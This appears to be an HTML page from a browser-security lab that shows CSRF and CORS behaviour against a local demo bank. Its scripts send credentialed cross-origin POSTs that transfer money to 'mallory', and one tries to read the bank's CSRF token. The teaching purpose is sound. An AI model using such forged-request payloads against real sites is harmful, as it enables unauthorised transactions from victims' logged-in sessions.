@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>fetch() attacks</title>
+<style>body { font-family: Segoe UI, Arial, sans-serif; margin: 20px; max-width: 900px; } pre { background: #eee; padding: 6px; }</style>
+</head>
+<body>
+<h2>fetch() from the attacker origin</h2>
+
+<h3>A. "Simple" request: POST with form content type</h3>
+<pre>fetch('http://localhost:8082/transfer', {
+  method: 'POST', credentials: 'include',
+  headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+  body: 'to=mallory&amp;amount=10'
+})</pre>
+<button onclick="simple()">Run A</button>
+<pre id="a"></pre>
+
+<h3>B. Non-simple request: POST with Content-Type: application/json</h3>
+<pre>fetch('http://localhost:8082/transfer', {
+  method: 'POST', credentials: 'include',
+  headers: {'Content-Type': 'application/json'},
+  body: '{"to":"mallory","amount":10}'
+})</pre>
+<button onclick="preflighted()">Run B</button>
+<pre id="b"></pre>
+
+<h3>C. Try to steal the CSRF token: GET the bank home page and read it</h3>
+<pre>fetch('http://localhost:8082/', {credentials: 'include'}).then(r =&gt; r.text())</pre>
+<button onclick="stealToken()">Run C</button>
+<pre id="c"></pre>
+
+<p>Open DevTools &gt; Network and Console before clicking. Then check the bank's request log.</p>
+<p><a href="index.html">back</a></p>
+
+<script>
+  function show(id, text) { document.getElementById(id).textContent = text; }
+
+  function simple() {
+    show('a', 'sending...');
+    fetch('http://localhost:8082/transfer', {
+      method: 'POST', credentials: 'include',
+      headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+      body: 'to=mallory&amount=10'
+    }).then(function (r) {
+      show('a', 'Got a response object?! status=' + r.status);
+    }).catch(function (e) {
+      show('a', 'JavaScript got: ' + e + '\n\nThe browser refused to hand the RESPONSE to this page (no Access-Control-Allow-Origin header).\n'
+        + 'But the REQUEST was already sent. Check the bank log: did the transfer execute?');
+    });
+  }
+
+  function stealToken() {
+    show('c', 'sending...');
+    fetch('http://localhost:8082/', {credentials: 'include'})
+      .then(function (r) { return r.text(); })
+      .then(function (html) {
+        var m = html.match(/name="_csrf" value="([^"]*)"/);
+        show('c', 'Read the page! token = ' + (m ? m[1] : '(not found)'));
+      }).catch(function (e) {
+        show('c', 'JavaScript got: ' + e + '\n\nThe bank page (with the token inside) may have been sent to the browser, but the same-origin policy\n'
+          + 'stops this page from reading it. This is exactly why a CSRF token works: the attacker cannot learn it.');
+      });
+  }
+
+  function preflighted() {
+    show('b', 'sending...');
+    fetch('http://localhost:8082/transfer', {
+      method: 'POST', credentials: 'include',
+      headers: {'Content-Type': 'application/json'},
+      body: '{"to":"mallory","amount":10}'
+    }).then(function (r) {
+      show('b', 'Got a response object?! status=' + r.status);
+    }).catch(function (e) {
+      show('b', 'JavaScript got: ' + e + '\n\napplication/json is not a "simple" content type, so the browser first sent an OPTIONS preflight.\n'
+        + 'The bank did not answer with CORS headers, so the real POST was NEVER sent (the bank log shows only an OPTIONS entry).');
+    });
+  }
+</script>
+</body>
+</html>
